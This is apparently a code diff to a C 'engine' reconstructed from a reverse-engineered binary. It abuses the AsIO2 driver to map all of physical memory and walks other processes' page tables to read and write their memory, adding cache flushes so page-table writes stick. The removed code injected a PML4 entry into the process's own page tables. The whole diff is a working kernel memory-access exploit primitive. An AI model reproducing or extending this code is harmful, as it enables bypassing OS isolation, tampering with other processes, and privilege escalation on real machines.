@@ -3,6 +3,9 @@
  * See engine_core.h for the mapping to the recovered sub_* routines.
  */
 #include "engine_core.h"
+#if defined(_M_X64) || defined(__x86_64__)
+#include <immintrin.h>
+#endif
 
 void engine_ctx_init(engine_ctx* ctx) {
     ctx->handle = 0;
@@ -24,6 +27,7 @@ void engine_ctx_init(engine_ctx* ctx) {
 void engine_cache_init(engine_cache* cache) {
     cache->cr3 = 0;
     cache->generation = (uint32_t)-1;
+    cache->have_pml4 = 0;
     cache->have_pdpt = 0;
     cache->have_pd = 0;
     cache->have_pt = 0;
@@ -48,10 +52,11 @@ int engine_phys_copy(engine_ctx* ctx, engine_ops* ops, uint64_t phys,
         return ENGINE_OK;
 
     if (ctx->identity_va != 0) {
-        /* Fast path: 1:1 physical window installed in our own page tables.
-           Direct dereference at identity_va + phys — no IOCTL (sub_180053A80
-           semantics: view_base + physical address). The window base maps
-           PA 0, so the physical address is the view offset. */
+        /* Fast path: one persistent 256 GiB view of \Device\PhysicalMemory
+           mapped at physical 0 — identity_va + phys addresses the byte
+           directly, no IOCTL (sub_180053A80 semantics). The AsIO2 views
+           are PAGE_NOCACHE, so clflush keeps UC accesses coherent with the
+           CPU's WB-cached aliases: flush before reads, after writes. */
         if (ctx->phys_upper != 0 && phys + len > ctx->phys_upper)
             return ENGINE_ERR_RANGE;
         int in_range = 0;
@@ -64,9 +69,25 @@ int engine_phys_copy(engine_ctx* ctx, engine_ops* ops, uint64_t phys,
         }
         if (ctx->range_count != 0 && !in_range)
             return ENGINE_ERR_RANGE;
+#if defined(_M_X64) || defined(__x86_64__)
+        {
+            char* v = (char*)(ctx->identity_va + phys);
+            for (uint64_t i = 0; i < len; i += 64)
+                _mm_clflush(v + i);
+            _mm_clflush(v + len - 1);
+        }
+#endif
         if (ops->view_copy(ops->user, ctx->identity_va, phys,
                            buf, len, write) != ENGINE_OK)
             return ENGINE_ERR_VIEW;
+#if defined(_M_X64) || defined(__x86_64__)
+        if (write) {
+            char* v = (char*)(ctx->identity_va + phys);
+            for (uint64_t i = 0; i < len; i += 64)
+                _mm_clflush(v + i);
+            _mm_clflush(v + len - 1);
+        }
+#endif
         return ENGINE_OK;
     }
 
@@ -88,6 +109,17 @@ int engine_phys_copy(engine_ctx* ctx, engine_ops* ops, uint64_t phys,
     status = ops->view_copy(ops->user, req.view, 0, buf, len, write);
     if (status != ENGINE_OK)
         status = ENGINE_ERR_VIEW;
+#if defined(_M_X64) || defined(__x86_64__)
+    if (write && status == ENGINE_OK) {
+        /* AsIO2 maps views PAGE_NOCACHE (0x204): a UC store lands in RAM
+           while the CPU's WB-dirty alias (page tables!) still holds the
+           old value — clflush the lines so paging walks see the write */
+        char* v = (char*)req.view;
+        for (uint64_t i = 0; i < len; i += 64)
+            _mm_clflush(v + i);
+        _mm_clflush(v + len - 1);
+    }
+#endif
 
     /* Always release the temporary mapping. */
     if (ops->unmap(ops->user, req.handle, req.view, req.object) != ENGINE_OK &&
@@ -149,6 +181,11 @@ int engine_walk(engine_ctx* ctx, engine_ops* ops, uint64_t cr3, uint64_t va,
 
 /* ---- cached page-table-page walk (cf. sub_180058F58 / sub_180059138) ---- */
 
+int engine_last_walk_stage = 0;   /* where the last cached walk failed */
+uint64_t engine_last_pml4e = 0;   /* the foreign PML4E the walk saw */
+uint64_t* engine_last_pml4_page = 0; /* the loaded foreign PML4 page */
+uint64_t engine_last_cr3 = 0;     /* CR3 whose PML4 page was loaded */
+
 static int cache_load_page(engine_ctx* ctx, engine_ops* ops, uint64_t phys,
                            uint64_t* page) {
     return engine_phys_copy(ctx, ops, phys, page, 0x1000, 0);
@@ -162,20 +199,36 @@ int engine_walk_cached(engine_ctx* ctx, engine_ops* ops, engine_cache* cache,
         /* (CR3, generation) mismatch: drop cached pages, reload lazily. */
         cache->cr3 = cr3m;
         cache->generation = ctx->generation;
+        cache->have_pml4 = 0;
         cache->have_pdpt = 0;
         cache->have_pd = 0;
         cache->have_pt = 0;
     }
 
-    /* PML4 page is kept in ctx->cached_pml4 (ctx +0x80) */
-    uint64_t pml4e = ctx->cached_pml4[(va >> 39) & 0x1FF];
-    if (cr3m != ctx->pml4_base2) {
-        /* sub_180058F58 requires (entry & 0x61) == 0x61 for foreign CR3s:
-           present(1) | user(4) | accessed(0x20) */
-        if ((pml4e & 0x61) != 0x61)
-            return ENGINE_ERR_NOTPRES;
-    } else if ((pml4e & 0x1) == 0) {
-        return ENGINE_ERR_NOTPRES;
+    /* PML4 page: the context-level cache (ctx +0x80) is valid ONLY for the
+       context's own CR3 (ARTIC: cache used only when the request CR3 equals
+       the global record's current CR3). Any foreign CR3 must load its own
+       PML4 page. */
+    uint64_t pml4e;
+    if (cr3m == ctx->pml4_base2) {
+        pml4e = ctx->cached_pml4[(va >> 39) & 0x1FF];
+        if ((pml4e & 0x1) == 0) { engine_last_walk_stage = 1; return ENGINE_ERR_NOTPRES; }
+    } else {
+        if (!cache->have_pml4) {
+            if (cache_load_page(ctx, ops, cr3m, cache->pml4) != ENGINE_OK)
+                return ENGINE_ERR_MAP;
+            cache->have_pml4 = 1;
+            engine_last_pml4_page = cache->pml4;
+            engine_last_cr3 = cr3m;
+        }
+        pml4e = cache->pml4[(va >> 39) & 0x1FF];
+        /* ARTIC's fresh walker required present|user|accessed, but the
+           accessed bit is NOT set for pages the kernel touched through
+           system-VA aliases (WriteProcessMemory) — require present, plus
+           user for user-space VAs */
+        uint64_t want = (va >> 63) ? 0x1u : 0x5u;
+        engine_last_pml4e = pml4e;
+        if ((pml4e & want) != want) { engine_last_walk_stage = 1; return ENGINE_ERR_NOTPRES; }
     }
     uint64_t pdpt_phys = pml4e & ROBRUN_PAGE_MASK;
 
@@ -185,10 +238,11 @@ int engine_walk_cached(engine_ctx* ctx, engine_ops* ops, engine_cache* cache,
         cache->have_pdpt = 1;
     }
     uint64_t pdpte = cache->pdpt[(va >> 30) & 0x1FF];
-    if ((pdpte & 0x1) == 0)
-        return ENGINE_ERR_NOTPRES;
-    if (pdpte & 0x80)           /* 1 GiB rejected on the cached path */
-        return ENGINE_ERR_NOTPRES;
+    if ((pdpte & 0x1) == 0) { engine_last_walk_stage = 2; return ENGINE_ERR_NOTPRES; }
+    if (pdpte & 0x80) {         /* 1 GiB large page: resolve directly */
+        *pa_out = (pdpte & ROBRUN_PAGE_MASK) + (va & 0x3FFFFFFFull);
+        return ENGINE_OK;
+    }
 
     if (!cache->have_pd) {
         if (cache_load_page(ctx, ops, pdpte & ROBRUN_PAGE_MASK, cache->pd)
@@ -197,8 +251,7 @@ int engine_walk_cached(engine_ctx* ctx, engine_ops* ops, engine_cache* cache,
         cache->have_pd = 1;
     }
     uint64_t pde = cache->pd[(va >> 21) & 0x1FF];
-    if ((pde & 0x1) == 0)
-        return ENGINE_ERR_NOTPRES;
+    if ((pde & 0x1) == 0) { engine_last_walk_stage = 3; return ENGINE_ERR_NOTPRES; }
     if (pde & 0x80) {           /* 2 MiB supported */
         *pa_out = (pde & ROBRUN_PAGE_MASK) + (va & 0x1FFFFFull);
         return ENGINE_OK;
@@ -211,8 +264,7 @@ int engine_walk_cached(engine_ctx* ctx, engine_ops* ops, engine_cache* cache,
         cache->have_pt = 1;
     }
     uint64_t pte = cache->pt[(va >> 12) & 0x1FF];
-    if ((pte & 0x1) == 0)
-        return ENGINE_ERR_NOTPRES;
+    if ((pte & 0x1) == 0) { engine_last_walk_stage = 4; return ENGINE_ERR_NOTPRES; }
     *pa_out = (pte & ROBRUN_PAGE_MASK) + (va & 0xFFFull);
     return ENGINE_OK;
 }
@@ -221,40 +273,25 @@ int engine_walk_cached(engine_ctx* ctx, engine_ops* ops, engine_cache* cache,
 
 int engine_setup_identity_map(engine_ctx* ctx, engine_ops* ops,
                               uint64_t own_pml4_phys) {
-    uint64_t pml4[512];
-    if (engine_phys_copy(ctx, ops, own_pml4_phys & ROBRUN_PAGE_MASK,
-                         pml4, 0x1000, 0) != ENGINE_OK)
+    (void)own_pml4_phys;
+    /* One persistent view of the whole physical space (256 GiB @ PA 0).
+       The AsIO2 map handler translates the bus address and maps
+       \Device\PhysicalMemory with ZwMapViewOfSection, returning
+       handle/view/object — kept alive for the payload's lifetime. No
+       page-table surgery: the OS manages the TLB for this mapping. */
+    uint64_t view = 0, object = 0, hnd = 0;
+    if (ops->map(ops->user, ENGINE_IDENTITY_GIB_COUNT << 30, 0,
+                 &hnd, &view, &object) != ENGINE_OK || view == 0)
         return ENGINE_ERR_MAP;
-
-    /* first free PML4 slot */
-    unsigned slot = 512;
-    for (unsigned i = 0; i < 512; i++) {
-        if (pml4[i] == 0) { slot = i; break; }
-    }
-    if (slot == 512)
-        return ENGINE_ERR_RANGE;
-
-    /* PML4E: PFN 0x17 | present|write|user|accessed (0x17 as observed) */
-    if (engine_phys_copy(ctx, ops,
-                         (own_pml4_phys & ROBRUN_PAGE_MASK) + 8 * slot,
-                         (void*)&(uint64_t){ENGINE_IDENTITY_PML4E},
-                         8, 1) != ENGINE_OK)
-        return ENGINE_ERR_MAP;
-
-    /* 256 PDPTEs at physical 0x17000: (j << 30) | 0x87 */
-    for (uint64_t j = 0; j < ENGINE_IDENTITY_GIB_COUNT; j++) {
-        uint64_t pdpte = (j << 30) | ENGINE_IDENTITY_PDPTE_FLAGS;
-        if (engine_phys_copy(ctx, ops,
-                             ENGINE_IDENTITY_PDPT_PHYS + 8 * j,
-                             &pdpte, 8, 1) != ENGINE_OK)
-            return ENGINE_ERR_MAP;
-    }
-
-    ctx->identity_va = (uint64_t)slot << 39;
+    ctx->identity_handle = hnd;
+    ctx->identity_object = object;
+    ctx->identity_va = view;
     ctx->generation++;
 
-    /* refresh the cached PML4 page (ctx +0x80) — now via the identity window */
-    if (engine_phys_copy(ctx, ops, own_pml4_phys & ROBRUN_PAGE_MASK,
+    /* refresh the cached PML4 page (ctx +0x80) — via the identity window;
+       skipped when the own CR3 isn't known yet (early setup) */
+    if (own_pml4_phys != 0 &&
+        engine_phys_copy(ctx, ops, own_pml4_phys & ROBRUN_PAGE_MASK,
                          ctx->cached_pml4, 0x1000, 0) != ENGINE_OK)
         return ENGINE_ERR_MAP;
 
